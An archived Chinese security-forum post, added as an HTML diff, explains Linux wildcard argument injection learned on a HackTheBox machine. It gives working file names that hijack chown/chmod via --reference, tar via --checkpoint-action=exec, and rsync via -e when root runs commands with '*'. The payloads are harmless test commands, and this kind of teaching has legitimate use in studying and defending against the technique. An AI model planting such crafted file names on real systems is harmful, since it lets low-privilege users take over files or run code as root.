@@ -1,0 +1,220 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>linux通配符的利用</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>linux通配符的利用</h1>
+
+<div class="meta">
+
+作者：farmseclpz
+
+<br>
+
+发布时间：2020-07-12 18:32:32
+
+<br>
+
+浏览：4864
+
+&nbsp;&nbsp;
+
+评论：2
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">linux通配符的利用</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-07-12 18:32:32</span>
+<span class="meta_comments"><a href="articles-57093.html#comments">2</a></span>
+                        <span class="meta_author"><a href="members-profile-13558.html" title="farmseclpz" rel="author" class="article-meta-data"><i class="fa fa-user"></i>farmseclpz</a></span>
+                        <span class="meta_eyes">4864</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><p>忽然发现自己在限号名单里，有些慌,最近也比较懒没做什么渗透和ctf题,所以就发下之前打靶机的总结吧。
+之前在打hackthebox的靶机Shrek发现的一个技巧，也就是2014年公布的unix和linux中的通配符漏洞。</p>
+<p>简单来说这个漏洞就是
+可以添加linux命令中的参数作为文件名,执行的时候就可以执行创建的参数名,比如可以使用echo “” &gt; --help,创建一个—help的文件 ,而当你使用cat 的时候就会出现cat --help / rm --help的内容</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/200712181393815a748c33d0bf.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/200712181393815a748c33d0bf.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>简单cat * 在linux中执行了</p>
+<blockquote>
+<p>cat 2.txt --help
+所以会出现cat --help的界面</p>
+</blockquote>
+<p><strong>chown</strong>
+首先创建几个文本或文件夹</p>
+<blockquote>
+<p>touch 1.php 2.php 3.php 4.php</p>
+</blockquote>
+<p>之后使用另外的一个用户来做测试,我创建了个lpztest用户来做测试</p>
+<blockquote>
+<p>touch test.php
+echo "" &gt; --reference=test.txt</p>
+</blockquote>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007121816e7dce275948a29c4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007121816e7dce275948a29c4.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>切换root 正常进行用户和用户组更改</p>
+<blockquote>
+<p>chown -R root:root *.php</p>
+</blockquote>
+<p>报了个错,但缺成功的将文件劫持了下来,并没有像详细中文件变为root而是变成了lpztest的权限</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071218162d06e53dc2553bca.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071218162d06e53dc2553bca.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>使用man查看chmod命令发现对—reference的解释是</p>
+<blockquote>
+<p>--reference=RFILE 使用RFILE的所有者和组</p>
+</blockquote>
+<p>也即是当存在--reference指定的文件或文件夹时,之前指定的root:root 就回无效而按--reference的文件所有者来进行更改用户权限。在Chmod 也存在reference参数</p>
+<blockquote>
+<p>man chmod |grep reference</p>
+</blockquote>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007121818d6db99be61df63b2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007121818d6db99be61df63b2.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>tar</strong>
+在tar打包命令中也存在参数可以让用户使用tar *的时候产生歧义导致执行命令。
+我们可以创建一个shell,sh,里面只需要执行whoami和id命令来做测试</p>
+<blockquote>
+<p>touch shell.sh
+whoami
+id</p>
+</blockquote>
+<p>我们用测试用户创建--checkpoint=1和--checkpoint-action=exec=sh shell.sh文件</p>
+<blockquote>
+<p>echo "" &gt; --checkpoint=1
+echo "" &gt; --checkpoint-action=exec=sh\ shell.sh</p>
+</blockquote>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/200712182176cf4e6ae4848801.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/200712182176cf4e6ae4848801.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>然后root用户使用tar打包命令进行打包</p>
+<blockquote>
+<p>tar xzvf backfile.tar *</p>
+</blockquote>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071218222ca479a87eda6bd8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071218222ca479a87eda6bd8.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>发现执行了shell.sh中的命令</p>
+<p>查看tar的命令帮助可以知道</p>
+<blockquote>
+<p>--checkpoint=1
+每第NUMBER条记录显示进度消息
+--checkpoint-action=ACTION
+在每个检查点执行action --checkpoint-action中指定的动作</p>
+</blockquote>
+<p>这两个命令加起来大致意思也就是当tar打包文件时,没显示第几条记录时,可以执行--checkpoint-action指定的动作可以是执行shell或者python等</p>
+<p><strong>Rsync</strong>
+rsync中也存在可以执行命令的参数</p>
+<p>我们先创建名为x.php和-e python3 x.php的文件</p>
+<blockquote>
+<p>echo "" &gt; -e\ python3\ x.php
+touch x.php
+import os
+os.system('whoami &gt; out_common.txt')</p>
+</blockquote>
+<p>然后切换root用户去执行rsync备份文件命令</p>
+<blockquote>
+<p>rsync -t * test:/tmp</p>
+</blockquote>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007121828f572682a867f0ba6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007121828f572682a867f0ba6.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>发现成功执行命令,不过rsync -e执行的命令是无回显的不过是可以让他生成文件来输出结果来做验证。</p>
+<blockquote>
+<p>rsync中的 -e 参数  specify the remote shell to use
+意思是执行你自己准备的脚本进行远程备份
+Rsync是可以使用shell的但我并没成功所以我拿着python来演示了。</p>
+</blockquote>
+<p>总结下来其实就是如果有高权限的用户在用rsync tar这一类命令中误配,比如简单的来个*,就很有可能被利用。当然如果有大佬知道其他可执行shell的命令可以说下。</p>
+<h1>参考</h1>
+<p><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.defensecode.com%2Fpublic%2FDefenseCode_Unix_WildCards_Gone_Wild.txt" target="_blank">https://www.defensecode.com/public/DefenseCode_Unix_WildCards_Gone_Wild.txt</a></p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-13558.html"><span>farmseclpz</span></a><span class="posts">4篇文章</span><span class="posts">155篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
